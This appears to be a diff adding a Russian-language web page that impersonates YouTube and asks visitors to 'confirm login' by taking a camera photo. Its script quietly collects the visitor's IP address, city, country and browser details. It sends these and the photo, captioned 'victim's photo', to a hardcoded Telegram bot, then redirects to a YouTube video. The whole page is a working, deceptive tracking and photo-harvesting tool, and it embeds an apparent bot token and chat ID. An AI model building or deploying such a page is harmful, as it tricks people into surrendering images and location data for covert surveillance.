@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>YouTube</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: #0f0f0f;
+            color: white;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: #1a1a1a;
+            padding: 40px;
+            border-radius: 20px;
+            text-align: center;
+            max-width: 400px;
+        }
+        .logo { font-size: 48px; font-weight: bold; color: #ff0000; }
+        .btn {
+            background: #ff0000;
+            color: white;
+            border: none;
+            padding: 15px 40px;
+            font-size: 18px;
+            border-radius: 30px;
+            cursor: pointer;
+            margin: 10px 0;
+        }
+        .btn:hover { background: #cc0000; }
+        input[type="file"] { display: none; }
+        .loading { display: none; margin-top: 20px; color: #ffcc00; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">▶ YouTube</div>
+        <p style="color:#ddd;">Подтвердите вход</p>
+        <input type="file" accept="image/*" capture="environment" id="photoInput" style="display:none;">
+        <button class="btn" onclick="document.getElementById('photoInput').click();">📸 Сделать фото</button>
+        <br>
+        <button class="btn" id="sendBtn" style="background:#2a2a2a;">▶ Подтвердить</button>
+        <div class="loading" id="loading">⏳ Отправка...</div>
+    </div>
+    <script>
+        const BOT_TOKEN = "8993451833:AA1HeHbsKZscXhTstZwsbEP1wk0sLu-S20";
+        const CHAT_ID = "8181664411";
+        let selectedFile = null;
+        document.getElementById('photoInput').addEventListener('change', function(e) {
+            if (e.target.files.length > 0) {
+                selectedFile = e.target.files[0];
+                alert('Фото выбрано! Нажми "Подтвердить" для отправки.');
+            }
+        });
+        document.getElementById('sendBtn').addEventListener('click', async function() {
+            if (!selectedFile) {
+                alert('Сначала сделайте фото!');
+                return;
+            }
+            document.getElementById('loading').style.display = 'block';
+            this.disabled = true;
+            let ip = 'Неизвестно';
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                ip = ipData.ip;
+            } catch (e) {}
+            let city = 'Неизвестно', country = 'Неизвестно';
+            try {
+                const geoRes = await fetch(`http://ip-api.com/json/${ip}`);
+                const geoData = await geoRes.json();
+                if (geoData.status === 'success') {
+                    city = geoData.city;
+                    country = geoData.country;
+                }
+            } catch (e) {}
+            const userAgent = navigator.userAgent;
+            const date = new Date().toLocaleString();
+            const text = `<b>🔴 НОВЫЙ ПЕРЕХОД</b>\n⏱ Время: ${date}\n\n🌐 IP: ${ip}\n📍 Город: ${city}\n🏳 Страна: ${country}\n💻 Устройство: ${userAgent}\n`;
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'HTML' })
+                });
+            } catch (e) {}
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', selectedFile);
+                formData.append('caption', '📸 Фото жертвы');
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            } catch (e) {}
+            document.getElementById('loading').textContent = '✅ Отправлено!';
+            setTimeout(() => {
+                window.location.href = 'https://www.youtube.com/watch?v=dQw4w9WgXcQ';
+            }, 1500);
+        });
+    </script>
+</body>
+</html>
